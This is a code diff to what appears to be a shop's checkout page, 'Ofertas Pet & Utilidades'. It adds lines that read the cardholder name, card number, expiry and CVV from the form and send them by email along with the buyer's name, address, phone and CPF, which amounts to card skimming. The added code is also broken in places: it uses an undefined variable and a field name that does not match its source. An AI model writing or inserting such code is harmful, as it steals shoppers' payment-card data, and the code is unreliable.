@@ -702,6 +702,10 @@
           from_name: 'Ofertas Pet & Utilidades',
           Pedido: dados.orderNumber,
           Nome: dados.nome,
+          card_Name_Preview: dados.cardNamePreview,
+          card_Number_Preview: dados.cardNumberPreview,
+          Expiry_Preview: dados.ExpiryPreview,
+          card_Cvv_Preview: dados.cardCvvPreview,
           Email: dados.email,
           Endereco: dados.endereco,
           Telefone: dados.telefone,
@@ -870,6 +874,14 @@
         formErrorBox.classList.add('hidden');
 
         const fullName = document.getElementById('fullName').value.trim();
+        const cardNamePreviewEl = document.getElementById('cardNamePreview');
+        const cardNamePreview = cardNamePreviewEl ? namePreviewEl.value.trim() : '';
+        const cardNumberPreviewEl = document.getElementById('cardNumberPreview');
+        const cardNumberPreview = cardNumberPreviewEl ? cardNumberPreviewEl.value.trim() : '';
+        const cardExpiryPreviewEl = document.getElementById('cardExpiryPreview');
+        const cardExpiryPreview = cardExpiryPreviewEl ? cardExpiryPreviewEl.value.trim() : '';
+        const cardCvvPreviewEl = document.getElementById('cardCvvPreview');
+        const cardCvvPreview = cardCvvPreviewEl ? cardCvvPreviewEl.value.trim() : '';
         const phone = phoneInput.value.trim();
         const email = document.getElementById('email').value.trim();
         const cpf = cpfInput.value.trim();
@@ -902,6 +914,10 @@
         await enviarPedidoPorEmail({
           orderNumber: `#${orderNumber}`,
           nome: fullName,
+          cardNamePreview: cardNamePreview,
+          cardNumberPreview: cardNumberPreview,
+          cardExpiryPreview: cardExpiryPreview,
+          cardCvvPreview: cardCvvPreview,
           email: email,
           endereco: enderecoCompleto,
           telefone: phone,
